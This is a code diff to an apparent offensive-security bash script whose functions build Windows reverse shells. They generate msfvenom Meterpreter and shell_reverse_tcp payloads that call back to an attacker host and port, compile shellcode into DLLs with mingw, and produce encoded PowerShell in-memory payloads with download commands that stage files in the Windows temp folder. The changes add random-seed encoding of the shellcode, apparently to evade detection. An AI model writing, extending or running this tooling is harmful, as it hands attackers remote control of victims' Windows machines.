@@ -13,11 +13,12 @@ get_meterpreter_reverse_shell() {
     if [[ -z $target_arch ]]; then
         target_arch="x64"
     fi
+    local temp_dir_local="$(prepare_windows_temp_dir)"
     local cmd="msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output"
     echo "$cmd"
     eval "$cmd"
     if [[ $payload_format == "exe" ]]; then
-        generate_windows_download "$payload_output" "C:\\Windows\\Temp\\$payload_output"
+        generate_windows_download "$payload_output" "$temp_dir_local\\$payload_output"
     fi
 }
 
@@ -42,13 +43,22 @@ get_dll_shellcode_reverse_shell() {
     if [[ -z $target_output ]]; then
         target_output="run_windows_dll_shellcode.dll"
     fi
+    local temp_dir_local="$(get_windows_temp_dir)"
     cp $SCRIPTDIR/../c/run_windows_dll_shellcode.c .
-    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f c -o $payload_output >> $trail_log
-    payload=$(cat $payload_output)
+    payload_output="shellcode.c"
+    payload_platform="windows"
+    payload_format="c"
+    generate_msfvenom_payload
+    HEX_SEED="0x$(od -An -N1 -tx1 /dev/urandom | tr -d ' ')"
+    cp $SCRIPTDIR/../python/encode_payload.py .
+    encoded_payload_output="$PWD/encoded_$payload_output"
+    python encode_payload.py $payload_output $encoded_payload_output $HEX_SEED
+    payload=$(cat $encoded_payload_output)
     payload=$(escape_sed "$payload")
     sed -i -E 's/\{payload\}/'"$payload"'/g' run_windows_dll_shellcode.c
     x86_64-w64-mingw32-gcc -shared -o "$target_output" run_windows_dll_shellcode.c
-    generate_windows_download "$target_output" "C:\\Windows\\Temp\\$target_output"
+    generate_windows_download "$target_output" "$temp_dir_local\\$target_output"
+    payload_file="$target_output"
 }
 
 
@@ -61,10 +71,11 @@ get_msfrunner_reverse_shell() {
     if [[ -f $target_zip_file ]]; then
         unzip -o $target_zip_file
     fi
+    local temp_dir_local="$(get_windows_temp_dir)"
     if [[ -f $target_build_dir/$target_src_dir.exe ]]; then
-        generate_windows_download "$target_build_dir\\$target_src_dir.exe" "C:\\Windows\\Temp\\$target_src_dir.exe"
+        generate_windows_download "$target_build_dir\\$target_src_dir.exe" "$temp_dir_local\\$target_src_dir.exe"
     fi
-    echo "c:\\Windows\\Temp\\$target_src_dir.exe"
+    echo "$temp_dir_local\\$target_src_dir.exe"
 }
 
 
@@ -125,15 +136,7 @@ get_powershell_reverse_shell_shellcode_cmd() {
 
 get_powershell_in_memory_shell() {
 
-    if [[ -z $host_port ]]; then
-        host_port=4444  # Default reverse shell port
-    fi
-    if [[ -z $host_ip ]]; then
-        host_ip=$(get_host_ip)
-    fi
-    if [[ -z $payload_type ]]; then
-        payload_type="windows/x64/shell_reverse_tcp"
-    fi
+    prepare_msfvenom
     msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f psh-reflection -o payload.ps1 >> $trail_log
     cmd=$(cat payload.ps1)
     cmd=$(encode_powershell "$cmd")
